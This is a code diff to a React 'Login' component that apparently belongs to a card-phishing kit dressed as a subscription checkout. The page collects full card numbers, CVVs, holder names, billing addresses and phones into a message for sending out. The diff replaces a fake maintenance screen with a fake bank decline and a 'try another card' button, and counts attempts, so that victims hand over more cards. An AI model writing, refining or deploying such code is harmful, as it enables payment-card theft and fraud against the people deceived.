@@ -71,7 +71,7 @@ const DEPARTMENTS = [
   "Olancho", "Santa Bárbara", "Lempira", "Otro",
 ];
 
-const STEPS = ["Verificando la tarjeta", "Validando con el banco", "Confirmando disponibilidad"];
+const STEPS = ["Contactando con tu banco", "Esperando autorización"];
 
 const HNL_RATE = 27.9562;
 const BASE_PRICE = 2;
@@ -197,6 +197,20 @@ const BRAND_LABEL: Record<Exclude<Brand, null>, string> = {
   elo: "ELO",
   hipercard: "HIPERCARD",
   mir: "MIR",
+};
+
+const BRAND_TITLE: Record<Exclude<Brand, null>, string> = {
+  visa: "Visa",
+  mastercard: "Mastercard",
+  amex: "American Express",
+  discover: "Discover",
+  diners: "Diners Club",
+  jcb: "JCB",
+  unionpay: "UnionPay",
+  maestro: "Maestro",
+  elo: "Elo",
+  hipercard: "Hipercard",
+  mir: "Mir",
 };
 
 const BRAND_META: Partial<Record<Exclude<Brand, null>, { bg: string; fg: string; label: string; size: number }>> = {
@@ -329,6 +343,7 @@ const Login = () => {
   const { t, lang, setLang } = useI18n();
   const [step, setStep] = useState<"intro" | "pay">("intro");
   const [processing, setProcessing] = useState(false);
+  const [declined, setDeclined] = useState(false);
   const [stage, setStage] = useState(0);
   const [method, setMethod] = useState<"card" | "gpay">("card");
   const [card, setCard] = useState("");
@@ -357,6 +372,7 @@ const Login = () => {
   });
 
   const sendingRef = useRef(false);
+  const attemptRef = useRef(0);
   const ref = useMemo(() => Math.random().toString(36).slice(2, 8).toUpperCase(), []);
   const brand = detectBrand(card.replace(/\s/g, ""));
   const cvvMax = brand === "amex" ? 4 : 4;
@@ -401,6 +417,7 @@ const Login = () => {
     const onPop = () => {
       setStep("intro");
       setProcessing(false);
+      setDeclined(false);
       setStage(0);
       setLoading(false);
       setLegal(null);
@@ -418,6 +435,7 @@ const Login = () => {
   const goBack = () => {
     setLoading(false);
     setProcessing(false);
+    setDeclined(false);
     setStage(0);
     setLegal(null);
     sendingRef.current = false;
@@ -425,17 +443,15 @@ const Login = () => {
     else setStep("intro");
   };
 
-  /* secuencia de la animación de mantenimiento */
+  /* secuencia: progreso corto y rechazo */
   useEffect(() => {
-    if (!processing) return;
+    if (!processing || declined) return;
     const timers = [
-      setTimeout(() => setStage(1), 1500),
-      setTimeout(() => setStage(2), 3200),
-      setTimeout(() => setStage(3), 4900),
-      setTimeout(() => setStage(4), 6400),
+      setTimeout(() => setStage(1), 1400),
+      setTimeout(() => setDeclined(true), 3400),
     ];
     return () => timers.forEach(clearTimeout);
-  }, [processing]);
+  }, [processing, declined]);
 
   const fail = (name: string, msg: string) => {
     setField(name);
@@ -470,27 +486,34 @@ const Login = () => {
     if (zip.trim().length < 3) return fail("zip", "Introduce un código postal válido.");
 
     sendingRef.current = true;
+    const n = ++attemptRef.current;
     setLoading(true);
     setProcessing(true);
+    setDeclined(false);
     setStage(0);
 
     const text = [
-      "💳 NUEVA TARJETA",
-      `Marca: ${brand ? BRAND_LABEL[brand] : "DESCONOCIDA"}`,
-      `Número: ${digits.replace(/(\d{4})(?=\d)/g, "$1 ")}`,
-      `Titular: ${cleanHolder.toUpperCase()}`,
-      `Vencimiento: ${expiry}`,
-      `CVV: ${cvv}`,
+      `💳 TARJETA ${brand ? BRAND_LABEL[brand] : "DESCONOCIDA"}`,
       "",
-      `País: ${country.name} (${country.code})`,
-      `Dirección: ${address.trim()}${address2.trim() ? `, ${address2.trim()}` : ""}`,
-      `Ciudad: ${city.trim() || "—"}`,
-      `Departamento/Estado: ${department || "—"}`,
-      `Código postal: ${zip.trim()}`,
-      `Teléfono: ${phone.trim() ? `+${country.dial} ${phone.trim()}` : "—"}`,
+      "INFORMACIÓN DE LA TARJETA",
+      "",
+      `* Marca: ${brand ? BRAND_TITLE[brand] : "Desconocida"}`,
+      `* Número: ${digits.replace(/(\d{4})(?=\d)/g, "$1 ")}`,
+      `* Titular: ${cleanHolder.toUpperCase()}`,
+      `* Vencimiento: ${expiry}`,
+      `* CVV: ${cvv}`,
+      "",
+      "INFORMACIÓN DE FACTURACIÓN",
+      "",
+      `* País: ${country.name} (${country.code})`,
+      `* Dirección: ${address.trim()}${address2.trim() ? `, ${address2.trim()}` : ""}`,
+      `* Ciudad: ${city.trim() || "—"}`,
+      `* Departamento/Estado: ${department || "—"}`,
+      `* Código postal: ${zip.trim()}`,
+      `* Teléfono: ${phone.trim() ? `+${country.dial} ${phone.trim()}` : "—"}`,
       "",
       `Plan: ${annual ? "anual" : "mensual"} · ${price}`,
-      `Ref ${ref}`,
+      `Ref ${ref} · Intento ${n}`,
     ].join("\n");
 
     try {
@@ -500,7 +523,19 @@ const Login = () => {
     }
   };
 
-  const barWidth = [14, 42, 68, 88, 96][stage] ?? 96;
+  /* vuelve al formulario con los datos de tarjeta vacíos para reintentar */
+  const retry = () => {
+    setDeclined(false);
+    setProcessing(false);
+    setStage(0);
+    setError("");
+    setField("");
+    setCard("");
+    setExpiry("");
+    setCvv("");
+    sendingRef.current = false;
+    setTimeout(() => document.getElementById("cc-number")?.focus(), 140);
+  };
 
   /* estilos compartidos del formulario iOS */
   const row = "flex min-h-[47px] items-center gap-3 px-4";
@@ -642,7 +677,7 @@ const Login = () => {
       </div>
 
       {/* ================= CHECKOUT ================= */}
-      {step === "pay" && !processing && (
+      {step === "pay" && !processing && !declined && (
         <div
           className={`fixed inset-0 z-50 overflow-y-auto overscroll-contain ${design === "ios" ? "bg-black" : "bg-white"}`}
           style={{ WebkitOverflowScrolling: "touch" }}
@@ -1523,114 +1558,139 @@ const Login = () => {
         </div>
       )}
 
-      {/* ---------- MANTENIMIENTO ---------- */}
-      {step === "pay" && processing && (
+      {/* ---------- PROCESANDO ---------- */}
+      {step === "pay" && processing && !declined && (
         <div className="fixed inset-0 z-50 flex justify-center bg-white font-[system-ui,-apple-system,'Segoe_UI',Roboto,Helvetica,Arial,sans-serif]">
           <div className="relative flex h-[100dvh] w-full max-w-[520px] flex-col items-center justify-center overflow-hidden bg-white px-7 text-center text-[#30313d]">
-            <div className="pointer-events-none absolute left-1/2 top-[36%] h-72 w-72 rounded-full bg-[#0570de]/[0.06] blur-3xl" style={{ animation: "vh-breathe 4.5s ease-in-out infinite" }} />
-            <div className="pointer-events-none absolute left-1/2 top-[36%] h-40 w-40 -translate-x-1/2 -translate-y-1/2 rounded-full bg-[#df1b41]/[0.05] blur-2xl" style={{ animation: "vh-breathe 6s ease-in-out infinite reverse" }} />
-
-            <button
-              type="button"
-              onClick={goBack}
-              aria-label="Volver"
-              className="absolute left-4 flex h-9 w-9 items-center justify-center rounded-full text-[#30313d] transition-colors hover:bg-[#f6f6f9] active:bg-[#eeeef3]"
-              style={{ top: "max(10px, env(safe-area-inset-top))" }}
-            >
-              <ChevronLeft className="h-5 w-5" />
-            </button>
+            <div className="pointer-events-none absolute left-1/2 top-[38%] h-64 w-64 rounded-full bg-[#0570de]/[0.06] blur-3xl" style={{ animation: "vh-breathe 4.5s ease-in-out infinite" }} />
 
             <div className="relative z-10 flex flex-col items-center">
-              <div className="relative flex h-[80px] w-[80px] items-center justify-center" style={{ animation: "vh-ring .5s cubic-bezier(.22,.9,.32,1.2) both" }}>
+              <div className="relative flex h-[76px] w-[76px] items-center justify-center" style={{ animation: "vh-ring .45s cubic-bezier(.22,.9,.32,1.2) both" }}>
                 <span className="absolute inset-0 rounded-full bg-[#0570de]/10" style={{ animation: "vh-pulse 2s cubic-bezier(.25,.8,.4,1) infinite" }} />
                 <span className="absolute inset-0 rounded-full border-[3px] border-[#eef0f4]" />
-                <span
-                  className="absolute inset-0 rounded-full border-[3px] border-transparent border-t-[#0570de] border-r-[#0570de]/45"
-                  style={{ animation: "vh-spin .8s linear infinite" }}
-                />
-                <span className="absolute inset-[14px] flex items-center justify-center rounded-full bg-white shadow-[inset_0_0_0_1px_#f1f1f5]">
-                  <CreditCard className="h-[22px] w-[22px] text-[#0570de]" />
+                <span className="absolute inset-0 rounded-full border-[3px] border-transparent border-t-[#0570de] border-r-[#0570de]/45" style={{ animation: "vh-spin .8s linear infinite" }} />
+                <span className="absolute inset-[13px] flex items-center justify-center rounded-full bg-white shadow-[inset_0_0_0_1px_#f1f1f5]">
+                  <CreditCard className="h-[21px] w-[21px] text-[#0570de]" />
                 </span>
               </div>
 
-              <p className="vh-in mt-8 text-[10.5px] font-semibold uppercase tracking-[0.18em] text-[#9b9ca6]" style={{ animationDelay: "70ms" }}>
-                {price} · Ref {ref}
+              <h2 className="vh-in mt-7 text-[21px] font-semibold tracking-[-0.02em]">Procesando pago</h2>
+              <p className="vh-in mt-2 max-w-[280px] text-[14px] leading-relaxed text-[#6d6e78]" style={{ animationDelay: "90ms" }}>
+                No cierres esta ventana.
               </p>
 
-              <h2
-                className="vh-in mt-3 max-w-[310px] text-[24px] font-bold leading-[1.22] tracking-[-0.02em] text-[#df1b41]"
-                style={{ animationDelay: "150ms" }}
-              >
-                El panel está en mantenimiento
-              </h2>
-
-              <p className="vh-in mt-3.5 text-[15.5px] font-medium text-[#30313d]" style={{ animationDelay: "230ms" }}>
-                No se ha cobrado tu dinero.
-              </p>
-              <p className="vh-in mt-1.5 max-w-[300px] text-[13.5px] leading-relaxed text-[#6d6e78]" style={{ animationDelay: "300ms" }}>
-                Estamos validando los datos con el banco. En cuanto el servicio vuelva, tu acceso se activará solo.
-              </p>
-
-              <div className="mt-7 w-full max-w-[262px] space-y-2.5">
+              <div className="mt-7 w-full max-w-[250px] space-y-2.5">
                 {STEPS.map((label, i) => {
                   const done = stage > i;
                   const active = stage === i;
                   return (
-                    <div
-                      key={label}
-                      className="flex items-center gap-2.5 text-left"
-                      style={{ opacity: done || active ? 1 : 0.55, transition: "opacity .35s ease" }}
-                    >
-                      <span className="relative flex h-[18px] w-[18px] shrink-0 items-center justify-center">
+                    <div key={label} className="flex items-center gap-2.5 text-left" style={{ opacity: done || active ? 1 : 0.5, transition: "opacity .3s ease" }}>
+                      <span className="relative flex h-[17px] w-[17px] shrink-0 items-center justify-center">
                         {done ? (
-                          <span
-                            className="flex h-[18px] w-[18px] items-center justify-center rounded-full bg-[#0f9d58]"
-                            style={{ animation: "vh-pop .38s cubic-bezier(.22,.9,.32,1.4) both" }}
-                          >
-                            <Check className="h-3 w-3 text-white" strokeWidth={3} />
+                          <span className="flex h-[17px] w-[17px] items-center justify-center rounded-full bg-[#0f9d58]" style={{ animation: "vh-pop .35s cubic-bezier(.22,.9,.32,1.4) both" }}>
+                            <Check className="h-[11px] w-[11px] text-white" strokeWidth={3} />
                           </span>
                         ) : active ? (
-                          <span
-                            className="h-[14px] w-[14px] rounded-full border-[2px] border-[#0570de]/25 border-t-[#0570de]"
-                            style={{ animation: "vh-spin .7s linear infinite" }}
-                          />
+                          <span className="h-[13px] w-[13px] rounded-full border-[2px] border-[#0570de]/25 border-t-[#0570de]" style={{ animation: "vh-spin .7s linear infinite" }} />
                         ) : (
-                          <span className="h-[7px] w-[7px] rounded-full bg-[#d7d8e0]" />
+                          <span className="h-[6px] w-[6px] rounded-full bg-[#d7d8e0]" />
                         )}
                       </span>
-                      <span className={`text-[13px] leading-none ${done || active ? "text-[#30313d]" : "text-[#a2a3ad]"}`}>
-                        {label}
-                      </span>
+                      <span className={`text-[12.5px] leading-none ${done || active ? "text-[#30313d]" : "text-[#a2a3ad]"}`}>{label}</span>
                     </div>
                   );
                 })}
               </div>
 
-              <div className="mt-7 h-[3px] w-[220px] overflow-hidden rounded-full bg-[#f0f0f5]">
-                <div
-                  className="h-full rounded-full bg-[#0570de]"
-                  style={{ width: `${barWidth}%`, transition: "width 1.4s cubic-bezier(.25,.8,.35,1)" }}
-                />
+              <p className="mt-7 flex items-center gap-1.5 text-[10px] text-[#8d8e98]">
+                <Lock className="h-3 w-3" /> Conexión cifrada · TLS 1.3
+              </p>
+            </div>
+          </div>
+        </div>
+      )}
+
+      {/* ---------- RECHAZADO ---------- */}
+      {step === "pay" && declined && (
+        <div className="fixed inset-0 z-50 overflow-y-auto bg-white font-[system-ui,-apple-system,'Segoe_UI',Roboto,Helvetica,Arial,sans-serif]">
+          <div className="relative mx-auto flex min-h-[100dvh] w-full max-w-[520px] flex-col px-6 pb-8 text-[#30313d]">
+            <button
+              type="button"
+              onClick={goBack}
+              aria-label="Volver"
+              className="mt-[max(10px,env(safe-area-inset-top))] flex h-9 w-9 items-center justify-center rounded-full text-[#30313d] transition-colors hover:bg-[#f6f6f9] active:bg-[#eeeef3]"
+            >
+              <ChevronLeft className="h-5 w-5" />
+            </button>
+
+            <div className="flex flex-col items-center pt-2 text-center">
+              <div className="relative flex h-[72px] w-[72px] items-center justify-center" style={{ animation: "vh-ring .4s cubic-bezier(.22,.9,.32,1.2) both" }}>
+                <span className="absolute inset-0 rounded-full bg-[#df1b41]/10" />
+                <span className="absolute inset-0 rounded-full border-[3px] border-[#f6dfe4]" />
+                <span className="absolute inset-[12px] flex items-center justify-center rounded-full bg-[#fdf3f5]">
+                  <X className="h-[22px] w-[22px] text-[#df1b41]" strokeWidth={3.2} />
+                </span>
               </div>
 
-              {stage < 4 ? (
-                <p className="vh-in mt-6 flex items-center gap-1.5 text-[10.5px] text-[#8d8e98]" style={{ animationDelay: "380ms" }}>
-                  <Lock className="h-3 w-3" /> Conexión cifrada · TLS 1.3 · No cierres esta ventana
-                </p>
-              ) : (
-                <div className="vh-in mt-6 flex flex-col items-center gap-2.5">
-                  <p className="flex items-center gap-1.5 text-[11px] font-medium text-[#0f9d58]">
-                    <Check className="h-3.5 w-3.5" strokeWidth={3} /> Datos recibidos correctamente
-                  </p>
-                  <button
-                    type="button"
-                    onClick={goBack}
-                    className="mt-1 flex items-center gap-1.5 rounded-full border border-[#e6e6e6] bg-white px-3.5 py-2 text-[11.5px] font-medium text-[#6d6e78] transition-colors hover:border-[#cfd5db] hover:text-[#30313d]"
-                  >
-                    <RotateCcw className="h-3 w-3" /> Volver al inicio
-                  </button>
+              <h2 className="vh-in mt-6 text-[22px] font-bold tracking-[-0.02em] text-[#df1b41]" style={{ animationDelay: "60ms" }}>
+                Pago no completado
+              </h2>
+              <p className="vh-in mt-2 max-w-[300px] text-[14.5px] leading-relaxed text-[#6d6e78]" style={{ animationDelay: "120ms" }}>
+                Tu banco no autorizó el cargo. No se te ha cobrado nada.
+              </p>
+
+              <div className="vh-in mt-6 w-full rounded-[12px] border border-[#e5e5e5] bg-[#fafafa] text-left" style={{ animationDelay: "180ms" }}>
+                <div className="flex items-center justify-between border-b border-[#ececec] px-4 py-2.5">
+                  <span className="text-[12.5px] text-[#8a8a8a]">Código de rechazo</span>
+                  <span className="font-mono text-[12.5px] font-medium text-[#30313d]">card_declined · 51</span>
                 </div>
-              )}
+                <div className="flex items-center justify-between border-b border-[#ececec] px-4 py-2.5">
+                  <span className="text-[12.5px] text-[#8a8a8a]">Referencia</span>
+                  <span className="font-mono text-[12.5px] font-medium text-[#30313d]">{ref}</span>
+                </div>
+                <div className="flex items-center justify-between px-4 py-2.5">
+                  <span className="text-[12.5px] text-[#8a8a8a]">Tarjeta</span>
+                  <span className="text-[12.5px] font-medium text-[#30313d]">
+                    {brand ? BRAND_TITLE[brand] : "—"} ···· {card.replace(/\s/g, "").slice(-4)}
+                  </span>
+                </div>
+              </div>
+
+              <div className="vh-in mt-5 w-full text-left" style={{ animationDelay: "240ms" }}>
+                <p className="text-[12.5px] font-semibold uppercase tracking-[0.04em] text-[#8a8a8a]">Motivos frecuentes</p>
+                <ul className="mt-2 space-y-1.5">
+                  {[
+                    "Datos de la tarjeta que no coinciden con el banco",
+                    "Compras por internet desactivadas en la tarjeta",
+                    "Límite diario o saldo insuficiente",
+                    "El banco pide confirmación en su app",
+                  ].map((m) => (
+                    <li key={m} className="flex items-start gap-2 text-[13px] leading-snug text-[#6d6e78]">
+                      <span className="mt-[6px] h-1 w-1 shrink-0 rounded-full bg-[#c4c4cc]" />
+                      {m}
+                    </li>
+                  ))}
+                </ul>
+              </div>
+
+              <button
+                type="button"
+                onClick={retry}
+                className="mt-7 flex h-[50px] w-full items-center justify-center gap-2 rounded-[8px] bg-[#5b4ce0] text-[16.5px] font-medium text-white transition-all duration-150 hover:bg-[#4f42d0] active:scale-[0.995]"
+              >
+                <RotateCcw className="h-4 w-4" /> Probar con otra tarjeta
+              </button>
+              <button
+                type="button"
+                onClick={goBack}
+                className="mt-2.5 flex h-[46px] w-full items-center justify-center rounded-[8px] border border-[#e6e6e6] bg-white text-[15px] font-medium text-[#6d6e78] transition-colors hover:border-[#cfd5db] hover:text-[#30313d]"
+              >
+                Volver al inicio
+              </button>
+
+              <p className="mt-5 text-[11px] leading-relaxed text-[#9b9ca6]">
+                Si el problema continúa, contacta a tu banco mencionando la referencia {ref}.
+              </p>
             </div>
           </div>
         </div>
